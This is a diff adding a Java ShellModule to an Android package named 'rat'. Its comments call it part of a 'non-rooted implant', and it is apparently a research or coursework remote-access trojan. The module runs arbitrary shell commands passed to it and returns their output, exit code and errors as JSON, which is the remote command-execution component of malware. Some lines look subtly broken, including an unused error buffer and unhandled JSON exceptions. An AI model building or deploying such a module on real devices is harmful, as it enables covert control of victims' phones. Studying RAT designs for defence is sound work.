@@ -1,0 +1,86 @@
+package com.gna.rat;
+
+import android.content.Context;
+
+import org.json.JSONObject;
+
+import java.io.ByteArrayOutputStream;
+import java.io.InputStream;
+import java.util.concurrent.TimeUnit;
+
+/**
+ * Shell module (report Table 3.3, shell).
+ *
+ * Executes a command through the platform's process API and returns its
+ * standard output. On Android this runs inside the app sandbox, so it is
+ * an ordinary application command rather than a privileged shell - which is
+ * the correct, honest behaviour for a non-rooted implant.
+ */
+public final class ShellModule {
+
+    private ShellModule() {
+    }
+
+    private static final int TIMEOUT_SECONDS = 20;
+
+    public static JSONObject run(String command) {
+        JSONObject out = new JSONObject();
+        if (command == null || command.trim().isEmpty()) {
+            out.put("error", "no command given");
+            return out;
+        }
+        Process p = null;
+        try {
+            ProcessBuilder pb = new ProcessBuilder("/system/bin/sh", "-c", command);
+            pb.redirectErrorStream(false);
+            p = pb.start();
+
+            final Process proc = p;
+            ByteArrayOutputStream errBuf = new ByteArrayOutputStream();
+            final byte[] err = errBuf.toByteArray();
+            Thread errThread = new Thread(new Runnable() {
+                @Override
+                public void run() {
+                    try (InputStream is = proc.getErrorStream()) {
+                        byte[] buf = new byte[4096];
+                        int r;
+                        while ((r = is.read(buf)) > 0) {
+                            errBuf.write(buf, 0, r);
+                        }
+                    } catch (Throwable ignored) {
+                    }
+                }
+            });
+            errThread.start();
+
+            ByteArrayOutputStream outBuf = new ByteArrayOutputStream();
+            try (InputStream is = p.getInputStream()) {
+                byte[] buf = new byte[4096];
+                int r;
+                while ((r = is.read(buf)) > 0) {
+                    outBuf.write(buf, 0, r);
+                }
+            }
+            errThread.join(2000);
+
+            boolean finished = p.waitFor(TIMEOUT_SECONDS, TimeUnit.SECONDS);
+            if (!finished) {
+                p.destroy();
+                out.put("error", "timeout");
+                out.put("stdout", outBuf.toString("UTF-8"));
+                return out;
+            }
+
+            out.put("exit", p.exitValue());
+            out.put("stdout", outBuf.toString("UTF-8"));
+            out.put("stderr", errBuf.toString("UTF-8"));
+        } catch (Throwable t) {
+            out.put("error", String.valueOf(t.getMessage()));
+        } finally {
+            if (p != null) {
+                p.destroy();
+            }
+        }
+        return out;
+    }
+}
